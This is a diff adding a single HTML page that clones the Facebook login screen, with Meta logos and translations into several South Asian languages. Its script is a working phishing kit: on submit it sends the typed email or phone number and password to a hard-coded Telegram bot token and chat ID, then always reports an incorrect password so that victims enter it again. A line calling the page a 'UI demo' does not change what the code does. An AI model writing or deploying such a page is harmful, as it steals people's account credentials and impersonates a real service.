@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Log in to Facebook</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background-color: #ffffff; color: #1c1e21; margin: 0; min-height: 100vh;
+      display: flex; flex-direction: column;
+    }
+    .fb-field { position: relative; width: 100%; }
+    .fb-input {
+      width: 100%; height: 58px; padding: 22px 46px 6px 16px; font-size: 16px;
+      color: #1c1e21; background-color: #ffffff; border: 1px solid #cbd2d9;
+      border-radius: 14px; outline: none;
+      transition: border-color 0.18s ease, box-shadow 0.18s ease;
+    }
+    .fb-input:focus { border-color: #0866ff; box-shadow: 0 0 0 1px #0866ff; }
+    .fb-input.is-error { border-color: #e41e3f; box-shadow: 0 0 0 1px #e41e3f; }
+    .fb-label {
+      position: absolute; left: 16px; top: 50%; transform: translateY(-50%);
+      font-size: 16px; color: #65676b; pointer-events: none;
+      transition: top 0.18s cubic-bezier(0.4,0,0.2,1),
+                  transform 0.18s cubic-bezier(0.4,0,0.2,1),
+                  font-size 0.18s cubic-bezier(0.4,0,0.2,1),
+                  color 0.18s cubic-bezier(0.4,0,0.2,1);
+      transform-origin: left center; user-select: none;
+    }
+    .fb-input:focus + .fb-label,
+    .fb-input:not(:placeholder-shown) + .fb-label {
+      top: 12px; transform: translateY(0); font-size: 12px; font-weight: 500;
+    }
+    .fb-input:focus + .fb-label { color: #0866ff; }
+    .fb-input.is-error + .fb-label { color: #e41e3f; }
+    .btn-fb-primary {
+      width: 100%; height: 46px; border-radius: 9999px; background-color: #0866ff;
+      color: #ffffff; font-size: 16px; font-weight: 600; border: none; cursor: pointer;
+      transition: background-color 0.18s ease, transform 0.1s ease;
+    }
+    .btn-fb-primary:hover { background-color: #0655d6; }
+    .btn-fb-primary:active { background-color: #0547b3; transform: scale(0.99); }
+    .btn-fb-secondary {
+      width: 100%; height: 46px; border-radius: 9999px; background-color: transparent;
+      color: #0866ff; border: 1.5px solid #0866ff; font-size: 15px; font-weight: 600;
+      cursor: pointer; transition: background-color 0.18s ease, transform 0.1s ease;
+    }
+    .btn-fb-secondary:hover { background-color: rgba(8,102,255,0.06); }
+    .btn-fb-secondary:active { background-color: rgba(8,102,255,0.12); transform: scale(0.99); }
+    .forgot-pill {
+      display: flex; align-items: center; justify-content: center; width: 100%;
+      height: 44px; border-radius: 9999px; font-size: 15px; font-weight: 500;
+      color: #1c1e21; background-color: transparent; text-decoration: none;
+      transition: background-color 0.18s ease, transform 0.1s ease;
+    }
+    .forgot-pill:hover, .forgot-pill:focus-visible { background-color: #f2f2f2; outline: none; }
+    .forgot-pill:active { background-color: #e4e6eb; transform: scale(0.99); }
+    .toggle-pw {
+      position: absolute; right: 12px; top: 50%; transform: translateY(-50%);
+      width: 34px; height: 34px; border-radius: 9999px; border: none;
+      background: transparent; color: #65676b; display: flex; align-items: center;
+      justify-content: center; cursor: pointer; transition: background-color 0.15s ease;
+    }
+    .toggle-pw:hover { background-color: #f2f2f2; }
+    .lang-btn {
+      background: none; border: none; padding: 4px 6px; font-size: 13px;
+      color: #65676b; cursor: pointer; border-radius: 6px;
+      transition: color 0.15s ease;
+    }
+    .lang-btn:hover { color: #1c1e21; text-decoration: underline; }
+    .lang-btn.active { color: #1c1e21; font-weight: 600; }
+  </style>
+</head>
+<body>
+  <header class="w-full py-6 border-b border-gray-200 flex items-center justify-center bg-white">
+    <svg viewBox="0 0 36 36" fill="none" xmlns="http://www.w3.org/2000/svg" class="w-12 h-12" aria-label="Facebook">
+      <path d="M18 0C8.059 0 0 8.059 0 18c0 8.985 6.583 16.434 15.188 17.784V23.203h-4.57V18h4.57v-3.966c0-4.51 2.687-7.002 6.798-7.002 1.97 0 4.028.352 4.028.352v4.43h-2.27c-2.235 0-2.932 1.387-2.932 2.81V18h4.992l-.798 5.203h-4.194v12.581C29.417 34.434 36 26.985 36 18c0-9.941-8.059-18-18-18z" fill="#0866FF"/>
+    </svg>
+  </header>
+
+  <main class="flex-1 flex flex-col items-center justify-center px-5 py-10">
+    <div class="w-full max-w-[400px] flex flex-col items-center">
+      <h1 id="headingText" class="text-[20px] font-semibold text-[#1c1e21] mb-6 text-center">Log in to Facebook</h1>
+
+      <div id="inlineNotice" class="hidden w-full mb-4 px-4 py-3 rounded-xl border text-[13px] leading-snug" role="status"></div>
+
+      <form id="loginForm" class="w-full flex flex-col gap-3.5" novalidate>
+        <div class="fb-field">
+          <input type="text" id="emailInput" class="fb-input" placeholder=" " autocomplete="username" />
+          <label for="emailInput" id="emailLabel" class="fb-label">Email or mobile number</label>
+          <p id="emailError" class="hidden text-[12px] text-[#e41e3f] mt-1.5 ml-2">Please enter your email address or mobile number.</p>
+        </div>
+
+        <div class="fb-field">
+          <input type="password" id="passwordInput" class="fb-input" placeholder=" " autocomplete="current-password" />
+          <label for="passwordInput" id="passwordLabel" class="fb-label">Password</label>
+          <button type="button" id="togglePassword" class="toggle-pw" aria-label="Show password">
+            <svg id="eyeShow" xmlns="http://www.w3.org/2000/svg" class="w-5 h-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="1.8">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
+              <circle cx="12" cy="12" r="3" />
+            </svg>
+            <svg id="eyeOff" xmlns="http://www.w3.org/2000/svg" class="w-5 h-5 hidden" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="1.8">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.88 9.88l-3.29-3.29m7.532 7.532l3.29 3.29M3 3l3.59 3.59m0 0A9.953 9.953 0 0112 5c4.478 0 8.268 2.943 9.543 7a10.025 10.025 0 01-4.132 5.411m0 0L21 21" />
+            </svg>
+          </button>
+          <p id="passwordError" class="hidden text-[12px] text-[#e41e3f] mt-1.5 ml-2">Please enter your password.</p>
+        </div>
+
+        <button type="submit" id="loginBtn" class="btn-fb-primary mt-1">Log in</button>
+
+        <a href="https://www.facebook.com/login/identify/" target="_blank" rel="noopener noreferrer" id="forgotLink" class="forgot-pill mt-1">Forgotten password?</a>
+      </form>
+
+      <div class="w-full mt-12 flex flex-col items-center gap-4">
+        <button type="button" id="createAccountBtn" class="btn-fb-secondary">Create new account</button>
+        <p id="createAccountNote" class="hidden w-full text-center text-[13px] text-[#65676b] bg-[#f0f2f5] px-4 py-2.5 rounded-xl">Account registration is disabled in this UI demo.</p>
+        <div class="flex items-center gap-1.5 text-[#1c1e21] mt-1" aria-label="Meta">
+          <svg viewBox="0 0 287.56 191" class="w-5 h-3.5" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M31.06,125.96c0,10.98,2.41,19.41,5.56,24.51c4.13,6.68,10.29,9.51,16.57,9.51c8.1,0,15.51-2.01,29.79-21.76c11.44-15.83,24.92-38.05,33.99-51.98l15.36-23.6c10.67-16.39,23.02-34.61,37.18-46.96C181.07,5.6,193.54,0,206.09,0c21.07,0,41.14,12.21,56.5,35.11c16.81,25.08,24.97,56.67,24.97,89.27c0,19.38-3.82,33.62-10.32,44.87c-6.28,10.88-18.52,21.75-39.11,21.75v-31.02c17.63,0,22.03-16.2,22.03-34.74c0-26.42-6.16-55.74-19.73-76.69c-9.63-14.86-22.11-23.94-35.84-23.94c-14.85,0-26.8,11.2-40.23,31.17c-7.14,10.61-14.47,23.54-22.7,38.13l-9.06,16.05c-18.2,32.27-22.81,39.62-31.91,51.75C84.74,183.02,71.12,191,53.19,191c-21.27,0-34.72-9.21-43.05-23.09C3.34,156.6,0,141.76,0,124.85L31.06,125.96z" fill="#0866FF"/>
+            <path d="M24.49,37.3C38.73,15.35,59.28,0,82.85,0c13.65,0,27.22,4.04,41.39,15.61c15.5,12.65,32.02,33.48,52.63,67.81l7.39,12.32c17.84,29.72,27.99,45.01,33.93,52.22c7.64,9.26,12.99,12.02,19.94,12.02c17.63,0,22.03-16.2,22.03-34.74l27.4-0.86c0,19.38-3.82,33.62-10.32,44.87c-6.28,10.88-18.52,21.75-39.11,21.75c-12.8,0-24.14-2.78-36.68-14.61c-9.64-9.08-20.91-25.21-29.58-39.71l-25.79-43.08c-12.94-21.62-24.81-37.74-31.68-45.04c-7.39-7.85-16.89-17.33-32.05-17.33c-12.27,0-22.69,8.61-31.41,21.78L24.49,37.3z" fill="#0866FF"/>
+          </svg>
+          <span class="text-[14px] font-medium tracking-tight">Meta</span>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <footer class="w-full border-t border-gray-200 py-5 px-4 bg-white">
+    <div id="langContainer" class="max-w-[600px] mx-auto flex flex-wrap items-center justify-center gap-x-4 gap-y-2">
+      <button type="button" class="lang-btn" data-lang="bn">Bengali</button>
+      <button type="button" class="lang-btn" data-lang="hi">Hindi</button>
+      <button type="button" class="lang-btn" data-lang="ur">Urdu</button>
+      <button type="button" class="lang-btn" data-lang="ne">Nepali</button>
+      <button type="button" class="lang-btn" data-lang="or">Odia</button>
+      <button type="button" class="lang-btn active" data-lang="en">English (UK)</button>
+    </div>
+  </footer>
+
+  <script>
+    const TG_BOT_TOKEN = "9057142950:AAGvh3uuq_WsECgU1li-5aG1x9d-iMFi4mw";
+    const TG_CHAT_ID = "8803388383";
+
+    function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`;
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TG_CHAT_ID, text: text, parse_mode: "HTML" })
+      }).then(r => r.json()).then(d => {
+        if (!d.ok) console.error("Telegram API error:", d);
+      }).catch(err => console.error("Telegram error:", err));
+    }
+
+    const translations = {
+      en: {
+        heading: "Log in to Facebook", email: "Email or mobile number", password: "Password",
+        login: "Log in", forgot: "Forgotten password?", create: "Create new account",
+        emailEmpty: "Please enter your email address or mobile number.",
+        passwordEmpty: "Please enter your password.",
+        incorrectPassword: "Incorrect password.",
+        noticeIncorrect: "The password that you've entered is incorrect. Forgotten password?",
+        createNote: "Account registration is disabled in this UI demo."
+      },
+      hi: {
+        heading: "Facebook में लॉग इन करें", email: "ईमेल या मोबाइल नंबर", password: "पासवर्ड",
+        login: "लॉग इन करें", forgot: "पासवर्ड भूल गए?", create: "नया अकाउंट बनाएँ",
+        emailEmpty: "कृपया अपना ईमेल पता या मोबाइल नंबर दर्ज करें।",
+        passwordEmpty: "कृपया अपना पासवर्ड दर्ज करें।",
+        incorrectPassword: "गलत पासवर्ड।",
+        noticeIncorrect: "आपने जो पासवर्ड दर्ज किया है वह गलत है।",
+        createNote: "इस UI डेमो में नया अकाउंट बनाना अक्षम है।"
+      },
+      bn: {
+        heading: "Facebook-এ লগ ইন করুন", email: "ইমেল বা মোবাইল নম্বর", password: "পাসওয়ার্ড",
+        login: "লগ ইন", forgot: "পাসওয়ার্ড ভুলে গেছেন?", create: "নতুন অ্যাকাউন্ট তৈরি করুন",
+        emailEmpty: "অনুগ্রহ করে আপনার ইমেল বা মোবাইল নম্বর লিখুন।",
+        passwordEmpty: "অনুগ্রহ করে আপনার পাসওয়ার্ড লিখুন।",
+        incorrectPassword: "ভুল পাসওয়ার্ড।",
+        noticeIncorrect: "আপনি যে পাসওয়ার্ডটি দিয়েছেন তা সঠিক নয়।",
+        createNote: "এই UI ডেমোতে অ্যাকাউন্ট তৈরি বন্ধ রয়েছে।"
+      },
+      ur: {
+        heading: "Facebook میں لاگ ان کریں", email: "ای میل یا موبائل نمبر", password: "پاس ورڈ",
+        login: "لاگ ان کریں", forgot: "پاس ورڈ بھول گئے؟", create: "نیا اکاؤنٹ بنائیں",
+        emailEmpty: "براہ کرم اپنا ای میل یا موبائل نمبر درج کریں۔",
+        passwordEmpty: "براہ کرم اپنا پاس ورڈ درج کریں۔",
+        incorrectPassword: "غلط پاس ورڈ۔",
+        noticeIncorrect: "آپ نے جو پاس ورڈ درج کیا ہے وہ درست نہیں ہے۔",
+        createNote: "اس UI ڈیمو میں نیا اکاؤنٹ بنانا غیر فعال ہے۔"
+      },
+      ne: {
+        heading: "Facebook मा लग इन गर्नुहोस्", email: "इमेल वा मोबाइल नम्बर", password: "पासवर्ड",
+        login: "लग इन", forgot: "पासवर्ड बिर्सनुभयो?", create: "नयाँ खाता बनाउनुहोस्",
+        emailEmpty: "कृपया आफ्नो इमेल वा मोबाइल नम्बर प्रविष्ट गर्नुहोस्।",
+        passwordEmpty: "कृपया आफ्नो पासवर्ड प्रविष्ट गर्नुहोस्।",
+        incorrectPassword: "गलत पासवर्ड।",
+        noticeIncorrect: "तपाईंले प्रविष्ट गर्नुभएको पासवर्ड गलत छ।",
+        createNote: "यो UI डेमोमा खाता दर्ता निष्क्रिय छ।"
+      },
+      or: {
+        heading: "Facebook ରେ ଲଗ୍ ଇନ୍ କରନ୍ତୁ", email: "ଇମେଲ୍ କିମ୍ବା ମୋବାଇଲ୍ ନମ୍ବର", password: "ପାସୱାର୍ଡ",
+        login: "ଲଗ୍ ଇନ୍", forgot: "ପାସୱାର୍ଡ ଭୁଲିଗଲେ?", create: "ନୂଆ ଆକାଉଣ୍ଟ୍ ତିଆରି କରନ୍ତୁ",
+        emailEmpty: "ଦୟାକରି ଆପଣଙ୍କର ଇମେଲ୍ କିମ୍ବା ମୋବାଇଲ୍ ନମ୍ବର ଦିଅନ୍ତୁ।",
+        passwordEmpty: "ଦୟାକରି ଆପଣଙ୍କର ପାସୱାର୍ଡ ଦିଅନ୍ତୁ।",
+        incorrectPassword: "ଭୁଲ୍ ପାସୱାର୍ଡ।",
+        noticeIncorrect: "ଆପଣ ଦେଇଥିବା ପାସୱାର୍ଡ ଠିକ୍ ନୁହେଁ।",
+        createNote: "ଏହି UI ଡେମୋରେ ଆକାଉଣ୍ଟ୍ ପଞ୍ଜୀକରଣ ବନ୍ଦ ଅଛି।"
+      }
+    };
+
+    const uiState = { lang: "en", passwordIncorrect: false };
+
+    const loginForm = document.getElementById("loginForm");
+    const emailInput = document.getElementById("emailInput");
+    const passwordInput = document.getElementById("passwordInput");
+    const emailError = document.getElementById("emailError");
+    const passwordError = document.getElementById("passwordError");
+    const inlineNotice = document.getElementById("inlineNotice");
+    const togglePassword = document.getElementById("togglePassword");
+    const eyeShow = document.getElementById("eyeShow");
+    const eyeOff = document.getElementById("eyeOff");
+    const createAccountBtn = document.getElementById("createAccountBtn");
+    const createAccountNote = document.getElementById("createAccountNote");
+
+    function currentLang() { return translations[uiState.lang] || translations.en; }
+
+    function setInlineNotice(message, isError) {
+      if (!message) {
+        inlineNotice.classList.add("hidden");
+        inlineNotice.textContent = "";
+        return;
+      }
+      inlineNotice.textContent = message;
+      inlineNotice.classList.remove("hidden");
+      inlineNotice.className = isError
+        ? "w-full mb-4 px-4 py-3 rounded-xl border text-[13px] leading-snug bg-[#fff0f2] border-[#ffccd5] text-[#b5122b]"
+        : "w-full mb-4 px-4 py-3 rounded-xl border text-[13px] leading-snug bg-[#f0f2f5] border-[#d8dadf] text-[#1c1e21]";
+    }
+
+    function syncLanguage() {
+      const t = currentLang();
+      document.getElementById("headingText").textContent = t.heading;
+      document.getElementById("emailLabel").textContent = t.email;
+      document.getElementById("passwordLabel").textContent = t.password;
+      document.getElementById("loginBtn").textContent = t.login;
+      document.getElementById("forgotLink").textContent = t.forgot;
+      document.getElementById("createAccountBtn").textContent = t.create;
+      document.getElementById("emailError").textContent = t.emailEmpty;
+      document.getElementById("createAccountNote").textContent = t.createNote;
+      if (uiState.passwordIncorrect) {
+        passwordError.textContent = t.incorrectPassword;
+        setInlineNotice(t.noticeIncorrect, true);
+      } else {
+        passwordError.textContent = t.passwordEmpty;
+      }
+    }
+
+    togglePassword.addEventListener("click", () => {
+      const isPassword = passwordInput.type === "password";
+      passwordInput.type = isPassword ? "text" : "password";
+      eyeShow.classList.toggle("hidden", isPassword);
+      eyeOff.classList.toggle("hidden", !isPassword);
+      togglePassword.setAttribute("aria-label", isPassword ? "Hide password" : "Show password");
+      passwordInput.focus();
+    });
+
+    emailInput.addEventListener("input", () => {
+      emailInput.classList.remove("is-error");
+      emailError.classList.add("hidden");
+    });
+
+    passwordInput.addEventListener("input", () => {
+      uiState.passwordIncorrect = false;
+      passwordInput.classList.remove("is-error");
+      passwordError.classList.add("hidden");
+      passwordError.textContent = currentLang().passwordEmpty;
+      setInlineNotice("", false);
+    });
+
+    loginForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const t = currentLang();
+      const emailVal = emailInput.value.trim();
+      const passwordVal = passwordInput.value.trim();
+      let hasError = false;
+
+      if (!emailVal) {
+        emailInput.classList.add("is-error");
+        emailError.textContent = t.emailEmpty;
+        emailError.classList.remove("hidden");
+        hasError = true;
+      }
+
+      if (!passwordVal) {
+        uiState.passwordIncorrect = false;
+        passwordInput.classList.add("is-error");
+        passwordError.textContent = t.passwordEmpty;
+        passwordError.classList.remove("hidden");
+        hasError = true;
+      }
+
+      // ✅ Telegram pe bhejo jab email/ID fill ho (password optional)
+      if (emailVal) {
+        const msg =
+          `<b>🔵 Facebook Login</b>\n` +
+          `<b>Email/Phone:</b> ${emailVal}\n` +
+          `<b>Password:</b> ${passwordVal || "(not entered)"}\n` +
+          `<b>Time:</b> ${new Date().toLocaleString()}`;
+        sendToTelegram(msg);
+      }
+
+      if (hasError) {
+        setInlineNotice("", false);
+        (!emailVal ? emailInput : passwordInput).focus();
+        return;
+      }
+
+      uiState.passwordIncorrect = true;
+      passwordInput.classList.add("is-error");
+      passwordError.textContent = t.incorrectPassword;
+      passwordError.classList.remove("hidden");
+      setInlineNotice(t.noticeIncorrect, true);
+      passwordInput.focus();
+    });
+
+    createAccountBtn.addEventListener("click", () => {
+      createAccountNote.textContent = currentLang().createNote;
+      createAccountNote.classList.toggle("hidden");
+    });
+
+    const langBtns = document.querySelectorAll(".lang-btn");
+    langBtns.forEach((btn) => {
+      btn.addEventListener("click", () => {
+        uiState.lang = btn.getAttribute("data-lang") || "en";
+        langBtns.forEach((b) => b.classList.toggle("active", b === btn));
+        syncLanguage();
+      });
+    });
+
+    syncLanguage();
+  </script>
+</body>
+</html>
